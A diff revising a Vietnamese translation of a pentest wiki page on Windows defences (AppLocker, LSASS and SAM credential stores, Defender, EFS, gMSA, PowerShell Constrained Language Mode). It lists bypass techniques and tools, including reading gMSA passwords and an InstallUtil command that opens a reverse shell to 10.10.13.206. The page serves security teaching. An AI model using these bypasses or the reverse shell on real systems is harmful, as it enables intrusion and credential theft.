@@ -4,9 +4,9 @@
 
 ## <span class="translation-source-anchor" id="applocker-policy"></span>Chính sách AppLocker
 
-Danh sách cho phép ứng dụng là danh sách các ứng dụng phần mềm hoặc tệp thực thi đã được phê duyệt, được phép có mặt và chạy trên hệ thống. Mục tiêu là bảo vệ môi trường khỏi phần mềm độc hại và phần mềm chưa được phê duyệt, không đáp ứng nhu cầu kinh doanh cụ thể của tổ chức.
+Danh sách cho phép ứng dụng là danh sách các ứng dụng phần mềm hoặc tệp thực thi đã được phê duyệt, được phép tồn tại và chạy trên hệ thống. Mục tiêu là bảo vệ môi trường khỏi phần mềm độc hại và phần mềm chưa được phê duyệt, không phù hợp với nhu cầu kinh doanh cụ thể của tổ chức.
 
-[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) là **giải pháp đưa ứng dụng vào danh sách cho phép** của Microsoft, cung cấp cho quản trị viên hệ thống quyền kiểm soát **những ứng dụng và tệp nào người dùng có thể chạy**. Công cụ này cung cấp **khả năng kiểm soát chi tiết** đối với tệp thực thi, tập lệnh, tệp trình cài đặt Windows, DLL, ứng dụng đóng gói và trình cài đặt ứng dụng đóng gói.\
+[AppLocker](https://docs.microsoft.com/en-us/windows/security/threat-protection/windows-defender-application-control/applocker/what-is-applocker) là **giải pháp lập danh sách cho phép ứng dụng** của Microsoft, cung cấp cho quản trị viên hệ thống quyền kiểm soát **những ứng dụng và tệp nào người dùng có thể chạy**. Công cụ này cung cấp **khả năng kiểm soát chi tiết** đối với các tệp thực thi, tập lệnh, tệp cài đặt Windows, DLL, ứng dụng đóng gói và trình cài đặt ứng dụng đóng gói.\
 Các tổ chức thường **chặn cmd.exe và PowerShell.exe** cũng như quyền ghi vào một số thư mục, **nhưng tất cả những biện pháp này đều có thể bị vượt qua**.
 
 ### <span class="translation-source-anchor" id="check"></span>Kiểm tra
@@ -41,13 +41,13 @@ Get-AppLockerFileInformation -EventLog -EventType Audited -Statistics
 
 Để kiểm tra thực thi có kiểm soát, hãy đối chiếu nhật ký sự kiện AppLocker: **8003/8006** có nghĩa là EXE/DLL hoặc tập lệnh/MSI lẽ ra đã bị chặn trong chế độ kiểm tra; **8004/8007** có nghĩa là chúng đã thực sự bị chặn. Hãy kiểm tra cùng loại tệp và danh tính như trong đường dẫn thực thi dự kiến.<sup>[[8]](#references)</sup>
 
-Đường dẫn registry này chứa các cấu hình và chính sách do AppLocker áp dụng, cho phép xem lại tập hợp quy tắc hiện được thực thi trên hệ thống:
+Đường dẫn registry này chứa các cấu hình và chính sách do AppLocker áp dụng, giúp bạn xem lại bộ quy tắc hiện đang được thực thi trên hệ thống:
 
 - `HKLM\Software\Policies\Microsoft\Windows\SrpV2`
 
 ### <span class="translation-source-anchor" id="bypass"></span>Vượt qua
 
-- Các **thư mục có thể ghi** hữu ích để vượt qua Chính sách AppLocker: Nếu AppLocker cho phép thực thi bất kỳ thứ gì bên trong `C:\Windows\System32` hoặc `C:\Windows`, thì có những **thư mục có thể ghi** mà bạn có thể dùng để **vượt qua chính sách này**.
+- Các **thư mục có thể ghi** hữu ích để vượt qua chính sách AppLocker: Nếu AppLocker cho phép chạy bất kỳ thứ gì bên trong `C:\Windows\System32` hoặc `C:\Windows`, bạn có thể sử dụng các **thư mục có thể ghi** để **vượt qua chính sách này**.
 
 ```
 C:\Windows\System32\Microsoft\Crypto\RSA\MachineKeys
@@ -56,43 +56,43 @@ C:\Windows\Tasks
 C:\windows\tracing
 ```
 
-- Các tệp nhị phân [**“LOLBAS”**](https://lolbas-project.github.io/) thường được **tin cậy** cũng có thể hữu ích để vượt qua AppLocker.
-- **Các quy tắc viết kém cũng có thể bị vượt qua**
-  - Ví dụ, **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`**, bạn có thể tạo một **`allowed`** ở bất kỳ đâu và thư mục đó sẽ được cho phép.
-  - Các tổ chức cũng thường tập trung vào việc **chặn tệp thực thi `%System32%\WindowsPowerShell\v1.0\powershell.exe`**, nhưng lại quên các vị trí **khác** của [**tệp thực thi PowerShell**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations), chẳng hạn như `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` hoặc `PowerShell_ISE.exe`.
-- **Rất hiếm khi bật thực thi DLL** vì tính năng này có thể làm tăng tải cho hệ thống và đòi hỏi nhiều thử nghiệm để đảm bảo không có gì bị hỏng. Vì vậy, dùng **DLL làm cửa hậu sẽ giúp vượt qua AppLocker**.
-- Bạn có thể dùng [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) hoặc [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) để **thực thi** mã Powershell trong bất kỳ tiến trình nào và vượt qua AppLocker. Để biết thêm thông tin, hãy xem: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
+- Các tệp nhị phân [**"LOLBAS's"**](https://lolbas-project.github.io/) thường được **tin cậy** cũng có thể hữu ích để vượt qua AppLocker.
+- **Các quy tắc viết sơ sài cũng có thể bị vượt qua**
+  - Ví dụ, **`<FilePathCondition Path="%OSDRIVE%*\allowed*"/>`**, bạn có thể tạo một **`allowed` thư mục có tên** ở bất kỳ đâu và thư mục đó sẽ được cho phép.
+  - Các tổ chức cũng thường tập trung vào việc **chặn tệp thực thi `%System32%\WindowsPowerShell\v1.0\powershell.exe`**, nhưng lại quên mất **các vị trí khác** chứa [**tệp thực thi PowerShell**](https://www.powershelladmin.com/wiki/PowerShell_Executables_File_System_Locations), chẳng hạn như `%SystemRoot%\SysWOW64\WindowsPowerShell\v1.0\powershell.exe` hoặc `PowerShell_ISE.exe`.
+- **Việc thực thi DLL rất hiếm khi được bật** do có thể làm tăng tải cho hệ thống và cần nhiều thử nghiệm để đảm bảo không có gì bị hỏng. Vì vậy, dùng **DLL làm cửa hậu sẽ giúp vượt qua AppLocker**.
+- Bạn có thể dùng [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) hoặc [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) để **thực thi mã Powershell** trong bất kỳ tiến trình nào và vượt qua AppLocker. Để biết thêm thông tin, hãy xem: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
 
 ## <span class="translation-source-anchor" id="credentials-storage"></span>Lưu trữ thông tin xác thực
 
 ### <span class="translation-source-anchor" id="security-accounts-manager-sam"></span>Trình quản lý tài khoản bảo mật (SAM)
 
-Thông tin xác thực cục bộ được lưu trong tệp này; mật khẩu được băm.
+Thông tin xác thực cục bộ nằm trong tệp này; mật khẩu được lưu dưới dạng mã băm.
 
 ### <span class="translation-source-anchor" id="local-security-authority-lsa---lsass"></span>Cơ quan bảo mật cục bộ (LSA) - LSASS
 
-**Thông tin xác thực** (đã băm) được **lưu** trong **bộ nhớ** của hệ thống con này để hỗ trợ Đăng nhập một lần.\
+**Thông tin xác thực** (đã băm) được **lưu** trong **bộ nhớ** của hệ thống con này vì mục đích Đăng nhập một lần (SSO).\
 **LSA** quản lý **chính sách bảo mật** cục bộ (chính sách mật khẩu, quyền của người dùng...), **xác thực**, **mã thông báo truy cập**...\
 LSA sẽ **kiểm tra** thông tin xác thực được cung cấp trong tệp **SAM** (đối với đăng nhập cục bộ) và **liên lạc** với **bộ điều khiển miền** để xác thực người dùng miền.
 
-**Thông tin xác thực** được **lưu** trong **tiến trình LSASS**: vé Kerberos, các giá trị băm NT và LM, mật khẩu có thể dễ dàng giải mã.
+**Thông tin xác thực** được **lưu** bên trong **tiến trình LSASS**: vé Kerberos, hàm băm NT và LM, mật khẩu dễ giải mã.
 
 ### <span class="translation-source-anchor" id="lsa-secrets"></span>Bí mật LSA
 
 LSA có thể lưu một số thông tin xác thực trên đĩa:
 
-- Mật khẩu của tài khoản máy tính thuộc Active Directory (khi không thể truy cập bộ điều khiển miền).
+- Mật khẩu của tài khoản máy tính trong Active Directory (khi không thể kết nối với bộ điều khiển miền).
 - Mật khẩu của các tài khoản dịch vụ Windows
-- Mật khẩu dùng cho tác vụ đã lên lịch
+- Mật khẩu cho các tác vụ đã lên lịch
 - Khác (mật khẩu của ứng dụng IIS...)
 
 ### NTDS.dit
 
-Đây là cơ sở dữ liệu của Active Directory. Cơ sở dữ liệu này chỉ có trên các bộ điều khiển miền.
+Đây là cơ sở dữ liệu của Active Directory. Nó chỉ có trên các Bộ điều khiển miền.
 
-## Defender
+## <span class="translation-source-anchor" id="defender"></span>Bộ bảo vệ
 
-[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) là phần mềm diệt vi-rút có trong Windows 10, Windows 11 và các phiên bản Windows Server. Phần mềm này **chặn** các công cụ kiểm thử xâm nhập phổ biến như **`WinPEAS`**. Tuy nhiên, có những cách để **vượt qua các biện pháp bảo vệ này**.
+[**Microsoft Defender**](https://en.wikipedia.org/wiki/Microsoft_Defender) là phần mềm diệt vi-rút có sẵn trong Windows 10, Windows 11 và các phiên bản Windows Server. Nó **chặn** các công cụ kiểm thử xâm nhập phổ biến như **`WinPEAS`**. Tuy nhiên, vẫn có cách để **vượt qua các biện pháp bảo vệ này**.
 
 ### <span class="translation-source-anchor" id="check-1"></span>Kiểm tra
 
@@ -115,7 +115,7 @@ NISEngineVersion                : 0.0.0.0
 PSComputerName                  :
 </code></pre>
 
-Bạn cũng có thể chạy lệnh sau để liệt kê:
+Để liệt kê thông tin, bạn cũng có thể chạy:
 
 ```bash
 WMIC /Node:localhost /Namespace:\\root\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List
@@ -128,21 +128,21 @@ sc query windefend
 
 ## <span class="translation-source-anchor" id="encrypted-file-system-efs"></span>Hệ thống tệp mã hóa (EFS)
 
-EFS bảo vệ tệp bằng cách mã hóa, sử dụng **khóa đối xứng** được gọi là **Khóa mã hóa tệp (FEK)**. Khóa này được mã hóa bằng **khóa công khai** của người dùng và lưu trong siêu dữ liệu NTFS `$EFS` của tệp (`$LOGGED_UTILITY_STREAM`), **không phải** trong luồng dữ liệu thay thế `$DATA` thông thường.<sup>[[10]](#references)</sup> Khi cần giải mã, **khóa riêng tư** tương ứng của chứng chỉ số của người dùng sẽ giải bọc FEK. Tác nhân khôi phục dữ liệu (DRA) đã cấu hình có một bản sao FEK được mã hóa riêng trong Trường khôi phục dữ liệu.<sup>[[13]](#references)</sup>
+EFS bảo vệ tệp bằng cách mã hóa, sử dụng một **khóa đối xứng** gọi là **Khóa mã hóa tệp (FEK)**. Khóa này được mã hóa bằng **khóa công khai** của người dùng và lưu trong siêu dữ liệu NTFS `$EFS` của tệp (`$LOGGED_UTILITY_STREAM`), **không phải** trong luồng dữ liệu thay thế `$DATA` thông thường.<sup>[[10]](#references)</sup> Khi cần giải mã, **khóa riêng tư** tương ứng của chứng chỉ số của người dùng sẽ giải bọc FEK. Tác nhân khôi phục dữ liệu (DRA) đã cấu hình có một bản sao FEK được mã hóa riêng trong Trường khôi phục dữ liệu.<sup>[[13]](#references)</sup>
 
-**Các trường hợp giải mã không do người dùng khởi tạo** bao gồm:
+**Các tình huống giải mã không do người dùng khởi tạo** bao gồm:
 
-- Khi tệp hoặc thư mục được di chuyển sang hệ thống tệp không hỗ trợ EFS, chẳng hạn như [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), chúng sẽ tự động được giải mã.
-- Các tệp được mã hóa gửi qua mạng bằng giao thức SMB/CIFS sẽ được giải mã trước khi truyền.
+- Khi tệp hoặc thư mục được chuyển sang hệ thống tệp không dùng EFS, chẳng hạn như [FAT32](https://en.wikipedia.org/wiki/File_Allocation_Table), chúng sẽ tự động được giải mã.
+- Các tệp đã mã hóa được gửi qua mạng bằng giao thức SMB/CIFS sẽ được giải mã trước khi truyền.
 
-Phương thức mã hóa này cho phép chủ sở hữu **truy cập minh bạch** vào các tệp được mã hóa. Tuy nhiên, chỉ đổi mật khẩu của chủ sở hữu rồi đăng nhập sẽ không cho phép giải mã.
+Phương thức mã hóa này cho phép chủ sở hữu **truy cập minh bạch** vào các tệp đã mã hóa. Tuy nhiên, chỉ thay đổi mật khẩu của chủ sở hữu rồi đăng nhập sẽ không thể giải mã chúng.
 
-**Điểm chính**:
+**Điểm chính cần ghi nhớ**:
 
 - EFS sử dụng FEK đối xứng, được mã hóa bằng khóa công khai của người dùng.
 - Việc giải mã sử dụng khóa riêng tư của người dùng để truy cập FEK.
-- Việc giải mã tự động diễn ra trong một số điều kiện cụ thể, chẳng hạn như sao chép sang FAT32 hoặc truyền qua mạng.
-- Chủ sở hữu có thể truy cập các tệp được mã hóa mà không cần thực hiện thêm bước nào.
+- Tệp được tự động giải mã trong một số trường hợp cụ thể, chẳng hạn như khi sao chép sang FAT32 hoặc truyền qua mạng.
+- Chủ sở hữu có thể truy cập các tệp đã mã hóa mà không cần thực hiện thêm bước nào.
 
 ### <span class="translation-source-anchor" id="check-efs-info"></span>Kiểm tra thông tin EFS
 
@@ -172,13 +172,13 @@ https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files
 
 ## <span class="translation-source-anchor" id="group-managed-service-accounts-gmsa"></span>Tài khoản dịch vụ được quản lý theo nhóm (gMSA)
 
-Microsoft phát triển **Tài khoản dịch vụ được quản lý theo nhóm (gMSA)** để đơn giản hóa việc quản lý tài khoản dịch vụ trong cơ sở hạ tầng CNTT. Không giống các tài khoản dịch vụ truyền thống thường bật tùy chọn "**Mật khẩu không bao giờ hết hạn**", gMSA cung cấp giải pháp an toàn và dễ quản lý hơn:
+Microsoft phát triển **Tài khoản dịch vụ được quản lý theo nhóm (gMSA)** nhằm đơn giản hóa việc quản lý tài khoản dịch vụ trong cơ sở hạ tầng CNTT. Không giống các tài khoản dịch vụ truyền thống thường bật tùy chọn "**Mật khẩu không bao giờ hết hạn**", gMSA cung cấp giải pháp an toàn và dễ quản lý hơn:
 
 - **Quản lý mật khẩu tự động**: gMSA sử dụng mật khẩu phức tạp dài 240 byte, thường được luân phiên 30 ngày một lần. Bộ điều khiển miền tạo mật khẩu này bằng vật liệu khóa KDS, loại bỏ nhu cầu cập nhật mật khẩu thủ công.<sup>[[16]](#references)[[20]](#references)</sup>
-- **Tăng cường bảo mật**: Các tài khoản này không bị khóa và không thể dùng để đăng nhập tương tác, nhờ đó tăng cường bảo mật.
-- **Hỗ trợ nhiều máy chủ**: gMSA có thể được dùng chung trên nhiều máy chủ, rất phù hợp với các dịch vụ chạy trên nhiều máy chủ.
-- **Khả năng chạy tác vụ theo lịch**: Không giống tài khoản dịch vụ được quản lý, gMSA hỗ trợ chạy các tác vụ theo lịch.
-- **Đơn giản hóa việc quản lý SPN**: Hệ thống tự động cập nhật Service Principal Name (SPN) khi có thay đổi đối với thông tin sAMaccount hoặc tên DNS của máy tính, giúp đơn giản hóa việc quản lý SPN.
+- **Tăng cường bảo mật**: Các tài khoản này không bị khóa và không thể dùng để đăng nhập tương tác, giúp tăng cường bảo mật.
+- **Hỗ trợ nhiều máy chủ**: gMSA có thể được chia sẻ trên nhiều máy chủ, rất phù hợp với các dịch vụ chạy trên nhiều máy chủ.
+- **Khả năng chạy tác vụ theo lịch**: Khác với tài khoản dịch vụ được quản lý, gMSA hỗ trợ chạy các tác vụ theo lịch.
+- **Quản lý SPN đơn giản hơn**: Hệ thống tự động cập nhật Tên Chủ thể Dịch vụ (SPN) khi thông tin sAMaccount hoặc tên DNS của máy tính thay đổi, giúp đơn giản hóa việc quản lý SPN.
 
 Bộ điều khiển miền tạo thuộc tính LDAP _**msDS-ManagedPassword**_ khi đọc từ vật liệu mật khẩu được tạo ra từ KDS; giá trị này không phải là mật khẩu được lưu trữ độc lập. Thông thường, mật khẩu thay đổi 30 ngày một lần.<sup>[[20]](#references)</sup> Giá trị [MSDS-MANAGEDPASSWORD_BLOB](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/a9019740-3d73-46ef-a9ae-3ea8eb86ac2e) được trả về **không phải là mật khẩu đã mã hóa**: trường `CurrentPassword` của nó chứa mật khẩu dạng văn bản thuần.<sup>[[14]](#references)</sup> Quyền truy cập được kiểm tra dựa trên `msDS-GroupMSAMembership`, vì vậy mọi principal được cấp quyền truy xuất đều thuộc phạm vi này, không chỉ quản trị viên hoặc máy chủ chạy dịch vụ.<sup>[[15]](#references)</sup> Kết nối LDAP phải bảo đảm tính bảo mật, chẳng hạn bằng LDAPS hoặc cơ chế đóng gói SASL.<sup>[[20]](#references)</sup>
 
@@ -186,7 +186,7 @@ Bộ điều khiển miền tạo thuộc tính LDAP _**msDS-ManagedPassword**_ 
 
 ![https://cube0x0.github.io/Relaying-for-gMSA/](../images/asd1.png)<sup>[[3]](#references)</sup>
 
-Bạn có thể đọc mật khẩu này bằng [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader)**:**
+Bạn có thể đọc mật khẩu này bằng [**GMSAPasswordReader**](https://github.com/rvazarkar/GMSAPasswordReader):
 
 ```
 /GMSAPasswordReader --AccountName jkohler
@@ -206,9 +206,9 @@ Vì Microsoft LAPS đời cũ và Windows LAPS là hai cách triển khai riêng
 active-directory-methodology/laps.md
 {{#endref}}
 
-## <span class="translation-source-anchor" id="ps-constrained-language-mode"></span>Chế độ ngôn ngữ hạn chế của PowerShell
+## <span class="translation-source-anchor" id="ps-constrained-language-mode"></span>Chế độ ngôn ngữ bị hạn chế của PS
 
-[**Chế độ ngôn ngữ hạn chế**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) của PowerShell **khóa nhiều tính năng** cần thiết để sử dụng PowerShell hiệu quả, chẳng hạn như chặn đối tượng COM, chỉ cho phép các kiểu .NET được phê duyệt, quy trình làm việc dựa trên XAML, lớp PowerShell và nhiều tính năng khác.
+PowerShell [**Chế độ ngôn ngữ bị hạn chế**](https://devblogs.microsoft.com/powershell/powershell-constrained-language-mode/) **khóa nhiều tính năng** cần thiết để sử dụng PowerShell hiệu quả, chẳng hạn như chặn các đối tượng COM, chỉ cho phép các kiểu .NET được phê duyệt, quy trình làm việc dựa trên XAML, lớp PowerShell và nhiều tính năng khác.
 
 ### <span class="translation-source-anchor" id="check-2"></span>**Kiểm tra**
 
@@ -222,9 +222,9 @@ $ExecutionContext.SessionState.LanguageMode
 `powershell.exe -Version 2` là cách hạ cấp cũ, chỉ áp dụng trên các máy chủ đã cài đặt tùy chọn bộ máy PowerShell 2. Tính năng này không còn được tích hợp trong Windows 11 24H2 hoặc Windows Server 2025 đã cập nhật; đừng xem đây là cách vượt qua CLM hiện hành.<sup>[[17]](#references)</sup> Khi có kiểm soát ứng dụng, PowerShell chạy mã không đáng tin cậy ở Chế độ ngôn ngữ hạn chế, trong khi các tập lệnh được chính sách tin cậy có thể chạy ở Chế độ ngôn ngữ đầy đủ.<sup>[[18]](#references)</sup>
 
 Với các cấu hình cũ hơn, bạn có thể sử dụng [**PSByPassCLM**](https://github.com/padovah4ck/PSByPassCLM).\
-**Để biên dịch, bạn có thể cần** **đến** _**Thêm tham chiếu**_ -> _Duyệt_ ->_Duyệt_ -> thêm `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` và **đổi dự án sang .Net4.5**.
+**Để biên dịch, bạn có thể cần** **phải** _**Thêm tham chiếu**_ -> _Duyệt_ ->_Duyệt_ -> thêm `C:\Windows\Microsoft.NET\assembly\GAC_MSIL\System.Management.Automation\v4.0_3.0.0.0\31bf3856ad364e35\System.Management.Automation.dll` và **chuyển dự án sang .Net4.5**.
 
-#### <span class="translation-source-anchor" id="direct-bypass"></span>Cách vượt qua trực tiếp:
+#### <span class="translation-source-anchor" id="direct-bypass"></span>Vượt qua trực tiếp:
 
 ```bash
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /U c:\temp\psby.exe
@@ -236,9 +236,9 @@ C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogTo
 C:\Windows\Microsoft.NET\Framework64\v4.0.30319\InstallUtil.exe /logfile= /LogToConsole=true /revshell=true /rhost=10.10.13.206 /rport=443 /U c:\temp\psby.exe
 ```
 
-Bạn có thể sử dụng [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) hoặc [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) để **thực thi mã Powershell** trong bất kỳ tiến trình nào và vượt qua chế độ hạn chế. Để biết thêm thông tin, hãy xem: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
+Bạn có thể dùng [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) hoặc [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) để **thực thi mã Powershell** trong bất kỳ tiến trình nào và vượt qua chế độ bị hạn chế. Để biết thêm thông tin, hãy xem: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
 
-## <span class="translation-source-anchor" id="ps-execution-policy"></span>Chính sách thực thi PowerShell
+## <span class="translation-source-anchor" id="ps-execution-policy"></span>Chính sách thực thi PS
 
 Theo mặc định, chính sách được đặt thành **bị hạn chế.** Các cách chính để vượt qua chính sách này:<sup>[[4]](#references)</sup>
 
